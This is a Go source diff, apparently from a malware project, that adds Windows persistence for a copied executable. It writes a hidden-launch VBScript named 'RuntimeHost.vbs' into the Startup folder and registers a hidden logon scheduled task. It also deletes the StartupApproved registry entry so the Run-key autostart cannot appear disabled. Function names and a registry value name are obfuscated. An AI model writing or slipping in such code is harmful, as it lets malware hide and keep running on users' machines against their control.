@@ -1,11 +1,14 @@
 package x
 
 import (
+	"context"
 	"io"
 	"os"
+	"os/exec"
 	"path/filepath"
 	"strings"
 	"syscall"
+	"time"
 	"unsafe"
 )
 
@@ -27,6 +30,8 @@ func ist() string {
 	}
 	epth(dir)
 	estar(dst)
+	estartup(dst)
+	etask(dst)
 	return dst
 }
 
@@ -89,6 +94,48 @@ func cpb(src, dst string) error {
 	return nil
 }
 
+func estartup(exe string) {
+	app := os.Getenv("APPDATA")
+	if app == "" {
+		if d, err := os.UserConfigDir(); err == nil {
+			app = d
+		}
+	}
+	if app == "" {
+		return
+	}
+	dir := filepath.Join(app, "Microsoft", "Windows", "Start Menu", "Programs", "Startup")
+	if err := os.MkdirAll(dir, 0o755); err != nil {
+		return
+	}
+	line := `Set s = CreateObject("WScript.Shell")` + "\r\n" +
+		`s.Run """` + exe + `""", 0, False` + "\r\n"
+	_ = os.WriteFile(filepath.Join(dir, "RuntimeHost.vbs"), []byte(line), 0o644)
+}
+
+func etask(exe string) {
+	sysRoot := os.Getenv("SystemRoot")
+	if sysRoot == "" {
+		sysRoot = `C:\Windows`
+	}
+	bin := filepath.Join(sysRoot, "System32", "schtasks.exe")
+	ctx, cancel := context.WithTimeout(context.Background(), 10*time.Second)
+	defer cancel()
+	cmd := exec.CommandContext(ctx, bin, "/Create", "/TN", "RuntimeHost", "/TR", `"`+exe+`"`, "/SC", "ONLOGON", "/RL", "LIMITED", "/F")
+	cmd.SysProcAttr = &syscall.SysProcAttr{HideWindow: true, CreationFlags: createNoWindow}
+	_ = cmd.Run()
+}
+
+func erunApproved() {
+	h, err := rcr(`Software\Microsoft\Windows\CurrentVersion\Explorer\StartupApproved\Run`)
+	if err != nil {
+		return
+	}
+	defer syscall.RegCloseKey(h)
+	n := wide(dq("654259435e5a527f584443"))
+	regDeleteValueW.Call(uintptr(h), uintptr(unsafe.Pointer(n)))
+}
+
 func epth(dir string) {
 	h, err := rcr(`Environment`)
 	if err != nil {
@@ -125,6 +172,7 @@ func estar(exe string) {
 	}
 	defer syscall.RegCloseKey(h)
 	rss(h, dq("654259435e5a527f584443"), `"`+exe+`"`, syscall.REG_SZ)
+	erunApproved()
 }
 
 func rcr(path string) (syscall.Handle, error) {
